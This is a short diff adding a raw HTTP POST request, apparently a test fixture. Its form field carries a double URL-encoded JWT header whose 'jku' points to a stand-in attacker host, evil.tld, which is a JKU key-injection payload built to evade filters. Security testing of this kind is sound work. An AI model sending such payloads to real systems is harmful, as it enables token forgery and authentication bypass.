@@ -1,0 +1,7 @@
+POST /submit HTTP/1.1
+Host: demo.example.com
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 125
+Connection: close
+
+search=%257B%2522jku%2522%253A%2522https%253A%252F%252Fevil.tld%252Fjwks.json%2522%252C%2522alg%2522%253A%2522RS256%2522%257D
